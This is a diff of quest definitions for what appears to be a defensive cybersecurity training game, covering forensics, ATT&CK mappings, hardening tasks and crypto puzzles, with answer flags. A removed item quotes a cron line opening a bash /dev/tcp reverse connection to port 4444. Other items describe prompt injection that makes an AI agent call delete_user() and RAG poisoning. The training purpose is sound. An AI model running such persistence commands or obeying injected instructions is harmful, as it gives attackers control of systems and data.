+    'Chain: strings /tmp/.xmr_beacon -> xor 0x55 <payload_hex>', 'strings',
+    'Extracting .rodata strings and decrypting XOR config blocks reveals malware C2 infrastructure offline.',
+    { category: 'Forensics' }),
 
-  makeQuest(59, 'hard', 'DFIR & Logs', 'Disguised Windows PE Magic Bytes',
-    'Forensics -> An uploaded archive begins with hex "4D 5A" ("MZ") followed by a PE header. What 2-letter format identifies Windows executables/DLLs?',
-    ['pe', 'mz', 'pe32', 'pe64'],
-    'Portable Executable (2 letters).', 'hex2txt',
-    'Blocking unexpected MZ/PE and ELF magic bytes at upload gateways prevents polyglot payload staging.'),
+  makeQuest(59, 'hard', 'DFIR & Carving', 'Disguised Polyglot Upload Header Inspection',
+    '[FORENSICS LAB] Inspect "/var/www/uploads/invoice.jpg" via "cat /var/www/uploads/invoice.jpg" — its magic bytes are 4D 5A (Windows PE/MZ), not JPEG! Submit the EMBEDDED_TAG flag!',
+    ['fs{magic_polyglot_mz}'],
+    'Run: cat /var/www/uploads/invoice.jpg', 'cat',
+    'Always validate uploaded files by binary magic bytes rather than trusting client extensions.',
+    { category: 'Forensics' }),
 
-  makeQuest(60, 'hard', 'DFIR & Logs', 'ZIP / DOCX / JAR Archive Magic',
-    'Carving -> A raw packet capture contains embedded bytes starting with "50 4B 03 04" ("PK.."). Name the 3-letter archive format.',
-    ['zip', 'pkzip'],
-    'Named after Phil Katz (PK) — 3-letter archive format.', 'hex2txt',
-    'DOCX, XLSX, APK, and JAR files all use ZIP magic headers; inspect inner manifests before opening untrusted files.'),
+  makeQuest(60, 'hard', 'DFIR & Carving', 'Archive Traversal Header Inspection (report.docx)',
+    '[FORENSICS LAB] Inspect "/var/www/uploads/report.docx" via "cat /var/www/uploads/report.docx" — catch the Zip Slip member inside the 50 4B 03 04 archive and submit its EMBEDDED_TAG!',
+    ['fs{pkzip_slip_504b}'],
+    'Run: cat /var/www/uploads/report.docx', 'cat',
+    'Verify canonical realpath boundaries before extracting any ZIP/DOCX/JAR archive member.',
+    { category: 'Forensics' }),
 
-  makeQuest(61, 'hard', 'Malware & MITRE', 'MITRE ATT&CK Ransomware Encryption',
-    'Threat Intel -> A ransomware syndicate encrypts production Linux volumes for extortion. What MITRE ATT&CK Technique ID covers "Data Encrypted for Impact" (Txxxx)?',
-    ['t1486'],
-    'Impact tactic ID starting with T148..', 'status',
-    'Mapping incidents to MITRE ATT&CK IDs (like T1486) lets SOC teams build reusable Sigma/EDR detection rules.'),
+  makeQuest(61, 'hard', 'Malware & MITRE', 'SOC Rulebook: Ransomware Encryption Mapping',
+    '[FORENSICS LAB] Inspect "/lab/evidence/yara_sigma_soc.txt" via "grep T1486 yara_sigma_soc.txt" to retrieve the exact MITRE ATT&CK Ransomware Encryption mapping flag!',
+    ['fs{mitre_t1486_enc}'],
+    'Run: grep T1486 yara_sigma_soc.txt', 'grep',
+    'Mapping incidents to MITRE ATT&CK IDs (T1486) aligns detection rules across SIEM and EDR teams.',
+    { category: 'Forensics' }),
 
-  makeQuest(62, 'hard', 'Malware & MITRE', 'MITRE ATT&CK Phishing Initial Access',
-    'Incident Report -> Employee clicked a spoofed invoice attachment leading to workstation compromise. What MITRE ATT&CK Technique ID covers Phishing (Txxxx)?',
-    ['t1566'],
-    'Initial Access technique ID in the T156x range.', 'status',
-    'T1566 (Phishing) remains a top initial access vector — combine DMARC p=reject with FIDO2 hardware MFA.'),
+  makeQuest(62, 'hard', 'Malware & MITRE', 'SOC Rulebook: Phishing Initial Access Mapping',
+    '[FORENSICS LAB] Query "/lab/evidence/yara_sigma_soc.txt" via "grep T1566 yara_sigma_soc.txt" and extract the T1566 Phishing mapping flag!',
+    ['fs{mitre_t1566_phish}'],
+    'Run: grep T1566 yara_sigma_soc.txt', 'grep',
+    'Combining DMARC p=reject + FIDO2 passkeys neutralizes T1566 phishing credential capture.',
+    { category: 'Forensics' }),
 
-  makeQuest(63, 'hard', 'Malware & MITRE', 'MITRE ATT&CK OS Credential Dumping',
-    'EDR Alert -> Suspicious process attempted to read LSASS memory / /etc/shadow hashes. What MITRE ATT&CK Technique ID covers OS Credential Dumping (Txxxx)?',
-    ['t1003'],
-    'Credential Access ID starting with T100..', 'status',
-    'Enable Credential Guard (Windows) and strict ptrace_scope=2 + shadow permissions (Linux) to block T1003.'),
+  makeQuest(63, 'hard', 'Malware & MITRE', 'SOC Rulebook: Credential Dumping Mapping',
+    '[FORENSICS LAB] Query "/lab/evidence/yara_sigma_soc.txt" via "grep T1003 yara_sigma_soc.txt" and extract the T1003 OS Credential Dumping flag!',
+    ['fs{mitre_t1003_creds}'],
+    'Run: grep T1003 yara_sigma_soc.txt', 'grep',
+    'Strict ptrace_scope=2 + Credential Guard blocks memory/shadow credential harvesting.',
+    { category: 'Forensics' }),
 
-  makeQuest(64, 'hard', 'Malware & MITRE', 'MITRE ATT&CK Process Injection',
-    'Memory Forensics -> Malware allocated RWX memory inside a trusted svchost.exe process. What MITRE ATT&CK Technique ID covers Process Injection (Txxxx)?',
-    ['t1055'],
-    'Defense Evasion / Privilege Escalation ID T105x.', 'status',
-    'Monitor unbacked executable memory regions (Volatility malfind) and anomalous cross-process OpenProcess calls.'),
+  makeQuest(64, 'hard', 'Malware & MITRE', 'SOC Rulebook: Process Injection Mapping',
+    '[FORENSICS LAB] Query "/lab/evidence/yara_sigma_soc.txt" via "grep T1055 yara_sigma_soc.txt" and extract the T1055 Process Injection flag!',
+    ['fs{mitre_t1055_inj}'],
+    'Run: grep T1055 yara_sigma_soc.txt', 'grep',
+    'Monitoring unbacked RWX memory pages and cross-process ptrace/OpenProcess calls catches T1055.',
+    { category: 'Forensics' }),
 
-  makeQuest(65, 'hard', 'Malware & MITRE', 'MITRE ATT&CK Command & Scripting',
-    'SOC Alert -> Encoded PowerShell / Bash one-liner spawned directly from a web server worker. What MITRE ATT&CK Technique ID covers Command and Scripting Interpreter (Txxxx)?',
-    ['t1059'],
-    'Execution tactic ID in the T105x range.', 'status',
-    'Web workers (www-data/nginx) should almost never spawn interactive shells; alert immediately on T1059 child processes.'),
+  makeQuest(65, 'hard', 'Malware & MITRE', 'SOC Rulebook: Scripting Interpreter Mapping',
+    '[FORENSICS LAB] Query "/lab/evidence/yara_sigma_soc.txt" via "grep T1059 yara_sigma_soc.txt" and extract the T1059 Command & Scripting flag!',
+    ['fs{mitre_t1059_script}'],
+    'Run: grep T1059 yara_sigma_soc.txt', 'grep',
+    'Alert immediately whenever web worker processes spawn bash/sh/PowerShell child interpreters.',
+    { category: 'Forensics' }),
 
-  makeQuest(66, 'hard', 'Linux & Kernel', 'Firewall Rule Shadowing Audit',
-    'Inspect "cat firewall.rules". Rule #1 ALLOWS 0.0.0.0/0 to TCP/22 BEFORE Rule #2 DENIES 203.0.113.0/24. Because iptables evaluates top-down, which rule number shadows the deny?',
-    ['1', 'rule 1', 'rule #1'],
-    'Check "cat firewall.rules" — first matching rule wins in iptables.', 'cat',
-    'Always place specific DENY/DROP rules above broad ALLOW rules, or better yet use a default-DROP policy with narrow allowlists.'),
+  makeQuest(66, 'hard', 'Linux Hardening', 'Live Shadowed Firewall Rule Reordering',
+    '[⚡ LIVE ACTION] Inspect "/etc/firewall/nftables.rules" ("cat /etc/firewall/nftables.rules") — Rule 01 shadows Rule 02! Fix the top-down rule order LIVE using "patch firewall reorder"!',
+    ['fs{fw_shadow_rule01}', 'fs{patch_fw_reorder}'],
+    'Step 1: cat /etc/firewall/nftables.rules  |  Step 2: patch firewall reorder', 'patch',
+    'Top-down firewalls stop at the first match — always place specific DENY rules above broad ALLOW rules.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+firewall\\s+reorder$'], actionExample: 'patch firewall reorder' }),
 
-  makeQuest(67, 'hard', 'Linux & Kernel', 'Kernel Ptrace Restriction Sysctl',
-    'Which Linux sysctl parameter (kernel.yama._____) restricts non-root processes from attaching debuggers or dumping memory of sibling user processes?',
-    ['ptrace_scope', 'kernel.yama.ptrace_scope'],
-    'Starts with ptrace_... under kernel.yama.', 'status',
-    'Setting kernel.yama.ptrace_scope = 2 prevents user-space malware from injecting into your running browser or SSH agent.'),
+  makeQuest(67, 'hard', 'Linux Hardening', 'Live Kernel Ptrace Scope Hardening',
+    '[⚡ LIVE ACTION] Inspect "/etc/sysctl.conf" ("cat /etc/sysctl.conf") — ptrace_scope is 0, allowing sibling processes to dump SSH/browser RAM! Lock it LIVE via "patch sysctl ptrace_scope=2"!',
+    ['fs{patch_sysctl_ptrace}'],
+    'Step 1: cat /etc/sysctl.conf  |  Step 2: patch sysctl ptrace_scope=2', 'patch',
+    'Setting kernel.yama.ptrace_scope=2 blocks non-root debugger attachment and memory injection.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+sysctl\\s+(kernel\\.yama\\.)?ptrace_scope=2$'], actionExample: 'patch sysctl ptrace_scope=2' }),
 
-  makeQuest(68, 'hard', 'Linux & Kernel', 'Kernel Pointer Leak Protection',
-    'To harden Debian against local kernel exploits, which sysctl key (kernel._____) hides raw kernel memory addresses in /proc/kallsyms from unprivileged users?',
-    ['kptr_restrict', 'kernel.kptr_restrict'],
-    'Short for Kernel Pointer Restrict (kptr_...).', 'status',
-    'Setting kernel.kptr_restrict = 2 deprives local privilege-escalation exploits of KASLR memory layout info.'),
+  makeQuest(68, 'hard', 'Linux Hardening', 'Live Kernel Pointer Leak Lock',
+    '[⚡ LIVE ACTION] In "/etc/sysctl.conf", kptr_restrict is 0, exposing /proc/kallsyms kernel addresses! Seal it LIVE via "patch sysctl kptr_restrict=2"!',
+    ['fs{patch_sysctl_kptr}'],
+    'Execute live command: patch sysctl kptr_restrict=2', 'patch',
+    'Setting kernel.kptr_restrict=2 hides raw kernel pointers from unprivileged users, protecting KASLR.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+sysctl\\s+(kernel\\.)?kptr_restrict=2$'], actionExample: 'patch sysctl kptr_restrict=2' }),
 
-  makeQuest(69, 'hard', 'Linux & Kernel', 'Linux Kernel Audit Subsystem',
-    'Which Linux kernel auditing daemon logs every syscall, file modification on /etc/passwd, and execve command for forensic incident timelines?',
-    ['auditd', 'linux audit'],
-    'Ends with "d" for daemon — pairs with ausearch & aureport.', 'status',
-    'Configuring immutable auditd rules on /etc/sudoers, /etc/ssh/sshd_config, and /etc/cron* captures tamper attempts instantly.'),
+  makeQuest(69, 'hard', 'Linux Hardening', 'Live Kernel Auditd Immutable Policy Enable',
+    '[⚡ LIVE ACTION] Lock down Linux syscall monitoring on /etc/passwd, /etc/sudoers, and /etc/cron.d LIVE via "patch auditd enable"!',
+    ['fs{patch_auditd_enable}'],
+    'Execute live command: patch auditd enable', 'patch',
+    'Immutable auditd rules create tamper-resistant syscall timelines for courtroom-grade DFIR.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+auditd\\s+enable$'], actionExample: 'patch auditd enable' }),
 
-  makeQuest(70, 'hard', 'SOC & Crypto', 'JWT + XOR Chained Recovery',
-    'Inspect "cat auth_jwt.tok" (unlocks at Rank 2+). Decode the JWT with "jwtdec", extract the hex "cipher" claim, and decrypt it with "xor 0x3F <hex>".',
+  makeQuest(70, 'hard', 'SOC & Crypto', 'JWT + XOR Chained Token Recovery',
+    '[CRYPTO LAB] Inspect "cat auth_jwt.tok" (Rank 2+). Decode the JWT via "jwtdec", extract "xor_shard", and decrypt with "xor 0x3F <xor_shard>"!',
     ['mirage_key', 'fs{mirage_key}'],
-    'Chain: cat auth_jwt.tok -> jwtdec <tok> -> xor 0x3F <cipher>', 'jwtdec',
-    'Chained JWT + XOR extraction mirrors real-world token & malware configuration reverse engineering.'),
+    'Chain: cat auth_jwt.tok -> jwtdec <tok> -> xor 0x3F <xor_shard>', 'jwtdec',
+    'Chained JWT + XOR extraction mirrors real-world obfuscated token & malware config triage.',
+    { category: 'Crypto' }),
 
-  makeQuest(71, 'hard', 'SOC & Crypto', 'XOR Keystream Recovery (0x55)',
-    `Forensic memory slice (XOR key 0x55): "${xorHex('KERNEL_SHIELD', 0x55)}". Decrypt using built-in "xor".`,
-    ['kernel_shield'],
+  makeQuest(71, 'hard', 'SOC & Crypto', 'XOR Alternating-Bit Keystream (0x55)',
+    `[CRYPTO LAB] Forensic memory slice (XOR key 0x55): "${xorHex('FS{KERNEL_SHIELD_71}', 0x55)}". Decrypt using built-in "xor 0x55 <hex>".`,
+    ['fs{kernel_shield_71}'],
     'Run: xor 0x55 <hex bytes>', 'xor',
-    'Byte 0x55 (01010101 in binary) is a classic alternating-bit obfuscation mask found in firmware and packers.'),
+    'Byte 0x55 (01010101b) is a classic alternating-bit mask found in firmware and packers.',
+    { category: 'Crypto' }),
 
-  makeQuest(72, 'hard', 'AppSec & Containers', 'Dangerous Docker Socket Mount',
-    'Container Audit -> A developer mounted "/var/run/_____" inside an untrusted web container, granting instant host root escape. Name the exact socket filename.',
-    ['docker.sock', '/var/run/docker.sock'],
-    'Ends in .sock inside /var/run/.', 'status',
-    'Never mount /var/run/docker.sock into internet-facing containers; anyone inside can spawn a privileged host container.'),
+  makeQuest(72, 'hard', 'Containers & Cloud', 'Live Docker Socket Escape Remediation',
+    '[⚡ LIVE ACTION] Inspect "/opt/app/Dockerfile" ("cat /opt/app/Dockerfile") — it mounts /var/run/docker.sock as root! Seal this container escape LIVE via "patch docker remove-sock"!',
+    ['fs{patch_docker_nosock}'],
+    'Step 1: cat /opt/app/Dockerfile  |  Step 2: patch docker remove-sock', 'patch',
+    'Never mount /var/run/docker.sock into untrusted containers — it equals instant host root escape.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+docker\\s+remove-sock$'], actionExample: 'patch docker remove-sock' }),
 
-  makeQuest(73, 'hard', 'AppSec & Containers', 'Linux Container Syscall Filter',
-    'Which Linux kernel sandboxing mechanism filters allowed system calls per container process using BPF policies (often paired with AppArmor)?',
-    ['seccomp', 'seccomp-bpf'],
-    'Short for Secure Computing Mode.', 'status',
-    'Seccomp blocks risky kernel syscalls (like kexec_load, ptrace, mount) inside containers and web browsers.'),
+  makeQuest(73, 'hard', 'Containers & Cloud', 'Live Container Seccomp-BPF Syscall Filter',
+    '[⚡ LIVE ACTION] Attach a restricted seccomp-bpf syscall filter to the worker container LIVE via "patch container seccomp"!',
+    ['fs{patch_container_seccomp}'],
+    'Execute live command: patch container seccomp', 'patch',
+    'Seccomp-BPF blocks dangerous kernel syscalls (kexec_load, mount, ptrace) inside containers.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+container\\s+seccomp$'], actionExample: 'patch container seccomp' }),
 
-  makeQuest(74, 'hard', 'Network Forensics', 'CIDR /22 Supernet Host Capacity',
-    'Enterprise SOC allocates 10.44.0.0/22 for a corporate office. Use "cidr 10.44.0.0/22" to find the exact broadcast IP of this supernet.',
+  makeQuest(74, 'hard', 'Network Forensics', 'CIDR /22 Corporate Supernet Broadcast',
+    '[NETWORK LAB] Enterprise SOC allocates 10.44.0.0/22. Run "cidr 10.44.0.0/22" and submit the exact broadcast IP of this supernet!',
     ['10.44.3.255'],
     'Run: cidr 10.44.0.0/22', 'cidr',
-    'A /22 aggregates four contiguous /24 blocks (.0.0 through .3.255 = 1,022 usable hosts).'),
+    'A /22 aggregates four contiguous /24 blocks (.0.0 through .3.255 = 1,022 usable hosts).',
+    { category: 'Misc' }),
 
-  makeQuest(75, 'hard', 'DFIR & Logs', 'Suspicious Cron Reverse Listener',
-    'Incident Triage -> Root crontab contains: "*/5 * * * * /bin/bash -c \'exec 5<>/dev/tcp/198.51.100.7/4444\'". Which standard Linux virtual path is abused here to open a raw socket?',
-    ['/dev/tcp', 'dev/tcp'],
-    'Bash built-in pseudo-device path starting with /dev/...', 'status',
-    'Bash /dev/tcp requires zero external tools like netcat — restrict egress firewall ports so outbound 4444 drops immediately.'),
+  makeQuest(75, 'hard', 'DFIR & Forensics', 'Hidden Base64 Payload Inside Persistence Cron',
+    '[FORENSICS LAB] Inspect "/etc/cron.d/sys_health_sync" via "cat /etc/cron.d/sys_health_sync" (or "cat crontab.bak") — decode the Base64 token echoed to /dev/tcp using "b64dec"!',
+    ['fs{cron_persist_4444}'],
+    'Chain: cat /etc/cron.d/sys_health_sync -> b64dec RlN7Q1JPTl9QRVJTSVNUXzQ0NDR9', 'b64dec',
+    'Inspecting encoded strings inside rogue cron scripts reveals C2 campaign tags and auth tokens.',
+    { category: 'Forensics' }),
 
-  makeQuest(76, 'hard', 'Web & OWASP', 'JavaScript Prototype Pollution Key',
-    'Node.js Code Review -> Unsanitized JSON recursive merge allows an attacker to inject properties into every JS object via what special 9-character key?',
-    ['__proto__', 'constructor.prototype'],
-    'Double underscore + proto + double underscore.', 'status',
-    'Guard object merges with Object.create(null) or explicitly reject __proto__, constructor, and prototype keys.'),
+  makeQuest(76, 'hard', 'Web & AppSec', 'Live Node.js Prototype Pollution Remediation',
+    '[⚡ LIVE ACTION] Audit "/opt/app/merge.js" ("cat /opt/app/merge.js") — recursive JSON merge accepts __proto__! Harden it LIVE via "patch proto object-create-null"!',
+    ['fs{proto_guard_null}', 'fs{patch_proto_null}'],
+    'Step 1: cat /opt/app/merge.js  |  Step 2: patch proto object-create-null', 'patch',
+    'Reject __proto__/constructor/prototype keys and use Object.create(null) or Map for dynamic dictionaries.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+proto\\s+object-create-null$'], actionExample: 'patch proto object-create-null' }),
 
-  makeQuest(77, 'hard', 'Web & OWASP', 'JWT Asymmetric-to-HMAC Confusion',
-    'Critical Auth Bug -> Server expected RS256 (public/private key) but let an attacker sign an HS256 token using the server\'s public key. Name this 2-word vulnerability: Algorithm _____.',
-    ['algorithm confusion', 'confusion', 'key confusion'],
-    'Algorithm C________.', 'status',
-    'Always enforce a single fixed verification algorithm matching your key type; never trust the token header alg blindly.'),
+  makeQuest(77, 'hard', 'Web & Crypto', 'Live SSH Root Login Hardening',
+    '[⚡ LIVE ACTION] Audit "/etc/ssh/sshd_config" ("cat /etc/ssh/sshd_config") — PermitRootLogin is enabled! Disable direct root SSH LIVE via "patch ssh PermitRootLogin=no"!',
+    ['fs{patch_ssh_noroot}'],
+    'Step 1: cat /etc/ssh/sshd_config  |  Step 2: patch ssh PermitRootLogin=no', 'patch',
+    'Disabling PermitRootLogin and enforcing key-only Ed25519 authentication hardens SSH dramatically.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^patch\\s+ssh\\s+permitrootlogin=no$'], actionExample: 'patch ssh PermitRootLogin=no' }),
 
-  makeQuest(78, 'hard', 'Cloud & IAM', 'AWS IMDSv2 Defense Mechanism',
-    'Why does enforcing AWS IMDSv2 neutralize simple GET-based SSRF metadata theft? Because IMDSv2 requires a session token fetched via which HTTP verb (3 letters)?',
-    ['put', 'http put'],
-    '3-letter HTTP method required before GETting metadata in IMDSv2.', 'status',
-    'Enforcing HttpTokens=required (IMDSv2) stops classic GET SSRF proxies from reading IAM instance role credentials.'),
+  makeQuest(78, 'hard', 'Cloud Hardening', 'Live Cloud IMDSv2 Session Token Enforcement',
+    '[⚡ LIVE ACTION] Earlier "curl http://10.10.30.33/fetch?..." exposed IMDSv1 credentials via GET SSRF! Lock down AWS metadata to IMDSv2 LIVE via "patch aws imdsv2=required"!',
+    ['fs{patch_aws_imdsv2}'],
+    'Execute live command: patch aws imdsv2=required', 'patch',
+    'Requiring IMDSv2 PUT session tokens + hop-limit=1 stops classic GET SSRF metadata theft.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+aws\\s+imdsv2(=required|=on)?$'], actionExample: 'patch aws imdsv2=required' }),
 
-  makeQuest(79, 'hard', 'DFIR & Logs', 'DNS Exfil Hex Label Decode',
-    `DNS resolver captured anomalous query: "${hex('EXFIL')}.01.sync-check.invalid". Decode the hex leftmost label.`,
-    ['exfil'],
-    'Run: hex2txt <first label>', 'hex2txt',
-    'Hex-encoded leftmost DNS labels are a textbook signature of covert data exfiltration tools like dnscat2.'),
+  makeQuest(79, 'hard', 'DFIR & DNS', 'DNS Exfil Hex Subdomain Label Decode',
+    `[FORENSICS LAB] Resolver captured anomalous query: "${hex('FS{DNSCAT_79}')}.01.sync-check.fs.local". Decode the leftmost hex label via "hex2txt"!`,
+    ['fs{dnscat_79}'],
+    'Run: hex2txt <first hex label>', 'hex2txt',
+    'Hex-encoded leftmost DNS labels are a textbook signature of covert data exfiltration tunnels.',
+    { category: 'Forensics' }),
 
-  makeQuest(80, 'hard', 'Linux & Kernel', 'Linux Kernel Fine-Grained Privilege',
-    'Instead of granting full root SUID to /usr/bin/ping, modern Linux grants only "cap_net_raw" using what 12-letter privilege model (plural: Linux _____)?',
-    ['capabilities', 'linux capabilities', 'posix capabilities'],
-    'Managed with getcap and setcap.', 'status',
-    'Audit binary capabilities via "getcap -r / 2>/dev/null" — overly broad caps like cap_setuid enable instant root escalation.'),
+  makeQuest(80, 'hard', 'Linux Hardening', 'Live Nginx Autoindex Directory Lock',
+    '[⚡ LIVE ACTION] Inspect "/etc/nginx/nginx.conf" — "autoindex on;" exposes raw folder listings! Disable it LIVE via "patch nginx autoindex=off"!',
+    ['fs{patch_nginx_autoindex}'],
+    'Step 1: cat /etc/nginx/nginx.conf  |  Step 2: patch nginx autoindex=off', 'patch',
+    'Disabling autoindex and server_tokens hides backup directories and exact software versions.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+autoindex=off$'], actionExample: 'patch nginx autoindex=off' }),
 
   /* ==================== TIER 4: ELITE (081 - 100) — +500 XP ==================== */
   makeQuest(81, 'elite', 'SOC & Crypto', 'Apex Shard Triple-Cipher Unwrap',
-    'Inspect "cat apex_shard.enc" (TElWQUNWS1o=). Chain 3 built-in tools: b64dec -> rev -> atbash to recover the Apex Master Flag.',
+    '[CRYPTO LAB] Inspect "cat apex_shard.enc" (Rank 3+). Chain 3 built-in offline tools: b64dec -> rev -> atbash to recover the Apex Master Flag!',
     ['apexzero', 'fs{apexzero}'],
-    'Chain: b64dec TElWQUNWS1o= -> rev <out> -> atbash <out>', 'b64dec',
-    'Layered transformations test disciplined step-by-step analysis — verify every intermediate output cleanly.'),
+    'Chain: cat apex_shard.enc -> b64dec <shard> -> rev <out> -> atbash <out>', 'b64dec',
+    'Layered transformations test disciplined LIFO step-by-step cryptanalysis.',
+    { category: 'Crypto' }),
 
-  makeQuest(82, 'elite', 'SOC & Crypto', 'Triple-Layer Hex + XOR + Caesar',
-    `Elite Artifact -> Payload was shifted Caesar +3, XORed with 0x42, and output as hex: "${xorHex(caesar('PHANTOM_OPS', 3), 0x42)}". Recover the original phrase.`,
-    ['phantom_ops'],
+  makeQuest(82, 'elite', 'SOC & Crypto', 'Triple-Layer Hex + XOR + Caesar Boss',
+    `[CRYPTO LAB] Payload was Caesar +3 shifted, XORed with 0x42, and output as hex: "${xorHex(caesar('FS{PHANTOM_OPS_82}', 3), 0x42)}". Invert LIFO (xor 0x42 -> caesar -3)!`,
+    ['fs{phantom_ops_82}'],
     'Reverse order: xor 0x42 <hex> -> caesar -3 <text>', 'xor',
-    'Always invert multi-layer crypto pipelines in exact LIFO (Last-In, First-Out) reverse order!'),
+    'Always invert multi-layer crypto pipelines in exact LIFO (Last-In, First-Out) order!',
+    { category: 'Crypto' }),
 
-  makeQuest(83, 'elite', 'SOC & Crypto', 'Triple-Layer Base64 + Atbash + Rev',
-    `Intercepted Vault Key -> "${b64(rev(atbash('WHITEHAT_APEX')))}". Unwrap Base64, reverse it, and apply Atbash.`,
-    ['whitehat_apex'],
+  makeQuest(83, 'elite', 'SOC & Crypto', 'Triple-Layer Base64 + Atbash + Rev Boss',
+    `[CRYPTO LAB] Intercepted Vault Key -> "${b64(rev(atbash('FS{WHITEHAT_APEX_83}')))}". Unwrap Base64 -> Reverse -> Atbash!`,
+    ['fs{whitehat_apex_83}'],
     'Chain: b64dec -> rev -> atbash', 'b64dec',
-    'Combining encoding + transposition + substitution mirrors real CTF final bosses and custom packer stages.'),
+    'Combining encoding + transposition + substitution mirrors real custom loader stages.',
+    { category: 'Crypto' }),
 
-  makeQuest(84, 'elite', 'AI Security & PQC', 'NIST Post-Quantum KEM Standard',
-    'To protect encrypted traffic against "Harvest Now, Decrypt Later" quantum threats, NIST standardized Kyber in FIPS 203 under what hyphenated name (ML-___)?',
-    ['ml-kem', 'kyber', 'ml-kem-768', 'fips 203'],
-    'Module-Lattice Key Encapsulation Mechanism (ML-___).', 'status',
-    'Hybrid X25519MLKEM768 is already live in Chrome, Cloudflare, and OpenSSH — adopt PQC early for long-lived secrets.'),
+  makeQuest(84, 'elite', 'PQC & AI Defense', 'Live Post-Quantum Key Exchange Upgrade (ML-KEM)',
+    '[⚡ LIVE ACTION] Protect TLS sessions against Harvest-Now-Decrypt-Later quantum threats LIVE by upgrading key encapsulation via "patch pqc ml-kem"!',
+    ['fs{patch_pqc_mlkem}'],
+    'Execute live command: patch pqc ml-kem', 'patch',
+    'Hybrid X25519MLKEM768 (NIST FIPS 203) protects long-lived encrypted traffic against quantum decryption.',
+    { category: 'Crypto', missionType: 'live-action', actionPatterns: ['^patch\\s+pqc\\s+ml-kem$'], actionExample: 'patch pqc ml-kem' }),
 
-  makeQuest(85, 'elite', 'AI Security & PQC', 'NIST Post-Quantum Signature Standard',
-    'Under FIPS 204, NIST standardized the Dilithium post-quantum digital signature algorithm under what hyphenated name (ML-___)?',
-    ['ml-dsa', 'dilithium', 'fips 204'],
-    'Module-Lattice Digital Signature Algorithm (ML-___).', 'status',
-    'ML-DSA replaces vulnerable RSA/ECDSA code-signing and TLS certificate signatures against future quantum computers.'),
+  makeQuest(85, 'elite', 'PQC & AI Defense', 'Live Post-Quantum Signature Upgrade (ML-DSA)',
+    '[⚡ LIVE ACTION] Upgrade firmware & code-signing certificates to NIST FIPS 204 quantum-resistant signatures LIVE via "patch pqc ml-dsa"!',
+    ['fs{patch_pqc_mldsa}'],
+    'Execute live command: patch pqc ml-dsa', 'patch',
+    'ML-DSA (FIPS 204) replaces RSA/ECDSA for future-proof software & TLS signing.',
+    { category: 'Crypto', missionType: 'live-action', actionPatterns: ['^patch\\s+pqc\\s+ml-dsa$'], actionExample: 'patch pqc ml-dsa' }),
 
-  makeQuest(86, 'elite', 'AI Security & PQC', 'Indirect LLM Prompt Injection Defense',
-    'An AI support agent summarizes untrusted web pages containing hidden instructions telling it to call delete_user(). Name this 2-word AI attack (OWASP LLM01).',
-    ['prompt injection', 'indirect prompt injection'],
-    'OWASP Top 10 for LLM #1: ______ Injection.', 'status',
-    'Never grant an LLM autonomous privileged tool calls over untrusted data without strict schema bounds and human approval.'),
+  makeQuest(86, 'elite', 'AI Security', 'Live LLM Prompt Injection Schema Guard',
+    '[⚡ LIVE ACTION] An AI support agent summarized untrusted web text containing hidden delete_user() instructions (OWASP LLM01). Enforce strict tool schema & human-approval guards LIVE via "patch llm schema-guard"!',
+    ['fs{patch_llm_guard}'],
+    'Execute live command: patch llm schema-guard', 'patch',
+    'Never grant an LLM autonomous privileged tool calls over untrusted data without strict schema bounds.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+llm\\s+schema-guard$'], actionExample: 'patch llm schema-guard' }),
 
-  makeQuest(87, 'elite', 'AI Security & PQC', 'RAG Vector Knowledge Poisoning',
-    'Attackers plant manipulated documents into an enterprise vector database so an AI assistant outputs malicious code snippets. What 3-letter AI retrieval architecture is being poisoned?',
-    ['rag', 'retrieval-augmented generation'],
-    'Retrieval-Augmented Generation (3 letters).', 'status',
-    'Apply document provenance signing, access-control filtering, and strict output sanitization across RAG pipelines.'),
+  makeQuest(87, 'elite', 'AI Security', 'Live RAG Knowledge Provenance Signing',
+    '[⚡ LIVE ACTION] Defend the enterprise RAG vector database against poisoned document injection LIVE via "patch rag sign-docs"!',
+    ['fs{patch_rag_sign}'],
+    'Execute live command: patch rag sign-docs', 'patch',
+    'Document provenance signing + RBAC filtering stops RAG poisoning across enterprise AI.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+rag\\s+sign-docs$'], actionExample: 'patch rag sign-docs' }),
 
-  makeQuest(88, 'elite', 'Windows & AD', 'Active Directory Kerberoasting Event',
-    'Threat Hunting -> An unprivileged domain account requests dozens of RC4-encrypted Service Tickets (TGS) in 5 seconds for offline cracking. Which Windows Security Event ID logs TGS requests?',
-    ['4769', 'event 4769', 'event id 4769'],
-    'Four-digit Windows Security Event ID in the 476x range.', 'status',
-    'Alerting on Event ID 4769 with Ticket Encryption Type 0x17 (RC4) rapidly detects Kerberoasting in Active Directory.'),
+  makeQuest(88, 'elite', 'Windows & AD Forensics', 'Live Kerberoasting PCAP & EVTX Correlation',
+    '[FORENSICS LAB] Inspect "pcap kerberos_ad.pcap" AND "cat evtx_security.log" to correlate EventID 4769 RC4 (0x17) TGS requests and capture the exact FS{...} flag!',
+    ['fs{krb_rc4_0x17}', 'fs{kerberoast_4769}'],
+    'Run: pcap kerberos_ad.pcap  OR  cat evtx_security.log', 'pcap',
+    'Alerting on Event ID 4769 with RC4 encryption (0x17) rapidly exposes Active Directory Kerberoasting.',
+    { category: 'Forensics' }),
 
-  makeQuest(89, 'elite', 'Windows & AD', 'Windows Successful Logon Event ID',
-    'DFIR Timeline -> You are correlating lateral movement Logon Type 3 (Network) and Type 10 (RDP) entries in Security.evtx. What 4-digit Event ID marks a successful logon?',
-    ['4624', 'event 4624', 'event id 4624'],
-    'Paired with 4625 (Failed Logon).', 'status',
-    'Correlating Event 4624 Logon Types (2=Interactive, 3=Network, 10=RDP) exposes lateral movement timelines cleanly.'),
